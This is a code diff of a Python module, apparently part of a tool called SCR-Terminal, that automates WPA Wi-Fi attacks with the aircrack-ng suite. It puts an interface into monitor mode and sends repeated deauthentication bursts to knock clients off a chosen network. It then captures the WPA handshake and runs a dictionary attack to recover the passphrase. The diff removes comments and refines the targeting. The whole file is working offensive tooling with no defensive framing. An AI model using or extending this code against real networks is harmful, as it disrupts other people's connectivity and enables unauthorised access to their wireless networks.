@@ -1,9 +1,4 @@
 #!/usr/bin/env python3
-"""
-SCR-Terminal - WPA Handshake Capture & Brute-Force Engine
-Uses airodump-ng/aircrack-ng for real handshake capture and dictionary attack.
-Requires: sudo apt install aircrack-ng
-"""
 
 import subprocess
 import threading
@@ -11,25 +6,15 @@ import time
 import os
 import glob
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Global State
-# ─────────────────────────────────────────────────────────────────────────────
-
 CAPTURES_DIR = os.path.join(os.path.dirname(os.path.abspath(__file__)), "captures")
 os.makedirs(CAPTURES_DIR, exist_ok=True)
 
 _hs_state = {}
-# { bssid: { "active": bool, "log": [...], "status": str, "cap_file": str } }
 
 _bf_state = {}
-# { bssid: { "active": bool, "log": [...], "status": str, "result": str } }
 
 _hs_threads = {}
 _bf_threads = {}
-
-# ─────────────────────────────────────────────────────────────────────────────
-# Helpers
-# ─────────────────────────────────────────────────────────────────────────────
 
 def _ts():
     return time.strftime("%H:%M:%S")
@@ -43,12 +28,8 @@ def _log(state_dict, bssid, msg):
     if len(state_dict[bssid]["log"]) > 300:
         state_dict[bssid]["log"].pop(0)
 
-# ─────────────────────────────────────────────────────────────────────────────
-# Wireless Interface Helper
-# ─────────────────────────────────────────────────────────────────────────────
-
 def _get_monitor_iface():
-    """Returns first wireless interface (monitor capable)."""
+    
     try:
         for iface in sorted(os.listdir("/sys/class/net")):
             if os.path.exists(f"/sys/class/net/{iface}/wireless") or \
@@ -58,58 +39,63 @@ def _get_monitor_iface():
         pass
     return "wlan0"
 
-def _set_monitor(iface):
+def _set_monitor(iface: str, channel: int = 6):
     try:
+        subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "no"], capture_output=True)
         subprocess.run(["sudo", "ip", "link", "set", iface, "down"], capture_output=True)
         subprocess.run(["sudo", "iw", "dev", iface, "set", "type", "monitor"], capture_output=True)
         subprocess.run(["sudo", "ip", "link", "set", iface, "up"], capture_output=True)
+        subprocess.run(["sudo", "iw", "dev", iface, "set", "channel", str(channel)], capture_output=True)
         return True
     except Exception:
         return False
 
-def _set_managed(iface):
+def _set_managed(iface: str):
     try:
         subprocess.run(["sudo", "ip", "link", "set", iface, "down"], capture_output=True)
         subprocess.run(["sudo", "iw", "dev", iface, "set", "type", "managed"], capture_output=True)
         subprocess.run(["sudo", "ip", "link", "set", iface, "up"], capture_output=True)
+        subprocess.run(["sudo", "nmcli", "device", "set", iface, "managed", "yes"], capture_output=True)
     except Exception:
         pass
-
-# ─────────────────────────────────────────────────────────────────────────────
-# Handshake Capture
-# ─────────────────────────────────────────────────────────────────────────────
 
 def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
     state = _hs_state[bssid]
     safe  = _safe_bssid(bssid)
     cap_prefix = os.path.join(CAPTURES_DIR, f"hs_{safe}")
 
+    try:
+        import wifi_engine
+        wifi_engine._state["scanning"] = False
+    except Exception:
+        pass
+
     _log(_hs_state, bssid, f"[*] Starting handshake capture for {ssid} ({bssid})")
     _log(_hs_state, bssid, f"[*] Interface: {iface} | Channel: {channel}")
-    _log(_hs_state, bssid, f"[*] Setting monitor mode...")
+    _log(_hs_state, bssid, f"[*] Locking interface to CH {channel} in monitor mode...")
 
-    if not _set_monitor(iface):
-        _log(_hs_state, bssid, "[!] Failed to set monitor mode. Trying anyway...")
+    if not _set_monitor(iface, channel):
+        _log(_hs_state, bssid, "[!] Failed to set monitor mode / channel. Trying anyway...")
     else:
-        _log(_hs_state, bssid, "[+] Monitor mode active.")
+        _log(_hs_state, bssid, f"[+] Monitor mode active & locked to CH {channel}.")
 
-    _log(_hs_state, bssid, f"[*] Launching airodump-ng on CH {channel}...")
+    _log(_hs_state, bssid, f"[*] Launching airodump-ng pinned to BSSID {bssid} on CH {channel}...")
     state["status"] = "CAPTURING"
 
     dump_proc = None
 
     def _send_deauth():
-        """Sends a deauth burst via aireplay-ng (isolated — never raises to outer scope)."""
+        
         try:
-            _log(_hs_state, bssid, "[*] Sending deauth burst to force client reconnect...")
+            subprocess.run(["sudo", "iw", "dev", iface, "set", "channel", str(channel)], capture_output=True)
+            _log(_hs_state, bssid, f"[*] Sending targeted deauth burst to {bssid} on CH {channel}...")
             proc = subprocess.Popen(
-                ["sudo", "aireplay-ng", "--deauth", "5", "-a", bssid, iface],
+                ["sudo", "aireplay-ng", "--deauth", "7", "-a", bssid, "--ignore-negative-one", iface],
                 stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True
             )
-            # Wait max 12s — if it doesn't finish, kill it cleanly
             try:
-                proc.communicate(timeout=12)
-                _log(_hs_state, bssid, "[*] Deauth burst sent. Listening for handshake...")
+                proc.communicate(timeout=10)
+                _log(_hs_state, bssid, f"[*] Deauth burst sent on CH {channel}. Listening for WPA 4-way handshake...")
             except subprocess.TimeoutExpired:
                 proc.kill()
                 _log(_hs_state, bssid, "[~] Deauth burst timeout — continuing capture...")
@@ -119,7 +105,12 @@ def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
             _log(_hs_state, bssid, f"[~] Deauth warning (non-fatal): {e}")
 
     try:
-        # ── Launch airodump-ng ───────────────────────────────────────────
+        from wifi_engine import _interface_busy
+        _interface_busy[iface] = f"HANDSHAKE_{safe}"
+    except Exception:
+        pass
+
+    try:
         dump_cmd = [
             "sudo", "airodump-ng",
             "--bssid", bssid,
@@ -138,12 +129,10 @@ def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
         state["_dump_proc"] = dump_proc
         _log(_hs_state, bssid, f"[*] airodump-ng started (PID {dump_proc.pid})")
 
-        # ── Initial deauth after 2s stabilization ───────────────────────
         time.sleep(2)
         if state["active"]:
             _send_deauth()   # isolated — cannot abort outer try/finally
 
-        # ── Monitor loop: poll every 2s, re-deauth every 20s ────────────
         cap_found     = False
         timeout_sec   = 90
         elapsed       = 0
@@ -155,12 +144,10 @@ def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
             last_deauth += 2
             _log(_hs_state, bssid, f"[~] Listening... {elapsed}s | Monitor mode: ACTIVE | CH{channel}")
 
-            # Re-send deauth burst every 20 seconds if still no handshake
             if last_deauth >= 20:
                 last_deauth = 0
                 _send_deauth()
 
-            # Check for captured pcap / cap file
             cap_files = glob.glob(cap_prefix + "*.cap") + glob.glob(cap_prefix + "*.pcap")
             if cap_files:
                 cap_file = sorted(cap_files)[-1]
@@ -191,7 +178,6 @@ def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
         _log(_hs_state, bssid, f"[!] Fatal capture error: {e}")
         state["status"] = "ERROR"
     finally:
-        # Always stop airodump-ng and restore managed mode
         if dump_proc and dump_proc.poll() is None:
             dump_proc.terminate()
             try:
@@ -200,11 +186,16 @@ def _capture_worker(bssid: str, channel: int, ssid: str, iface: str):
                 dump_proc.kill()
         _log(_hs_state, bssid, "[*] Restoring managed mode...")
         _set_managed(iface)
+        try:
+            from wifi_engine import _interface_busy
+            _interface_busy.pop(iface, None)
+        except Exception:
+            pass
         state["active"] = False
         _log(_hs_state, bssid, "[*] Capture session ended. Interface restored to managed mode.")
 
 def start_handshake_capture(bssid: str, channel: int = 6, ssid: str = "Target", iface: str = None) -> dict:
-    """Starts WPA handshake capture for the given BSSID."""
+    
     if bssid in _hs_state and _hs_state[bssid].get("active"):
         return {"status": "already_active", "bssid": bssid}
 
@@ -228,14 +219,14 @@ def start_handshake_capture(bssid: str, channel: int = 6, ssid: str = "Target", 
     return {"status": "started", "bssid": bssid, "iface": iface}
 
 def stop_handshake_capture(bssid: str) -> dict:
-    """Stops an active handshake capture session."""
+    
     if bssid in _hs_state:
         _hs_state[bssid]["active"] = False
         _log(_hs_state, bssid, "[*] Capture stopped by user.")
     return {"status": "stopped"}
 
 def get_handshake_status(bssid: str) -> dict:
-    """Returns current capture status and log for a BSSID."""
+    
     if bssid not in _hs_state:
         return {"status": "idle", "log": [], "cap_file": None}
     s = _hs_state[bssid]
@@ -248,23 +239,19 @@ def get_handshake_status(bssid: str) -> dict:
     }
 
 def save_handshake(bssid: str) -> dict:
-    """Returns path to the captured .cap file for download."""
+    
     if bssid not in _hs_state or not _hs_state[bssid].get("cap_file"):
         return {"status": "error", "msg": "No capture file found"}
     return {"status": "ok", "file": _hs_state[bssid]["cap_file"]}
 
 def list_captures() -> list:
-    """Lists all .cap files in the captures directory."""
+    
     files = []
     for f in sorted(glob.glob(os.path.join(CAPTURES_DIR, "*.cap")) +
                     glob.glob(os.path.join(CAPTURES_DIR, "*.pcap"))):
         size = round(os.path.getsize(f) / 1024, 1)
         files.append({"name": os.path.basename(f), "path": f, "size_kb": size})
     return files
-
-# ─────────────────────────────────────────────────────────────────────────────
-# Brute-Force (Dictionary Attack)
-# ─────────────────────────────────────────────────────────────────────────────
 
 def _bruteforce_worker(bssid: str, cap_file: str, wordlist: str):
     state = _bf_state[bssid]
@@ -304,7 +291,6 @@ def _bruteforce_worker(bssid: str, cap_file: str, wordlist: str):
             clean = line.strip()
             if not clean:
                 continue
-            # Filter useful lines only
             if any(k in clean.lower() for k in ["key found", "tested", "current", "master", "keys/s", "failed", "passphrase"]):
                 _log(_bf_state, bssid, f"    {clean}")
                 if "key found" in clean.lower():
@@ -328,12 +314,10 @@ def _bruteforce_worker(bssid: str, cap_file: str, wordlist: str):
         _log(_bf_state, bssid, f"[*] Brute-force session ended.")
 
 def start_bruteforce(bssid: str, wordlist: str, cap_file: str = None) -> dict:
-    """Starts aircrack-ng dictionary attack against a captured handshake."""
-    # If no cap file provided, find from state
+    
     if not cap_file:
         cap_file = _hs_state.get(bssid, {}).get("cap_file")
         if not cap_file:
-            # Try to find any capture for this bssid
             safe = _safe_bssid(bssid)
             files = glob.glob(os.path.join(CAPTURES_DIR, f"hs_{safe}*.cap"))
             if files:
@@ -361,7 +345,7 @@ def start_bruteforce(bssid: str, wordlist: str, cap_file: str = None) -> dict:
     return {"status": "started", "bssid": bssid, "cap_file": cap_file, "wordlist": wordlist}
 
 def stop_bruteforce(bssid: str) -> dict:
-    """Stops a running brute-force session."""
+    
     if bssid in _bf_state:
         _bf_state[bssid]["active"] = False
         proc = _bf_state[bssid].get("_proc")
@@ -371,7 +355,7 @@ def stop_bruteforce(bssid: str) -> dict:
     return {"status": "stopped"}
 
 def get_bruteforce_status(bssid: str) -> dict:
-    """Returns current brute-force status and log."""
+    
     if bssid not in _bf_state:
         return {"status": "idle", "log": [], "result": None}
     s = _bf_state[bssid]
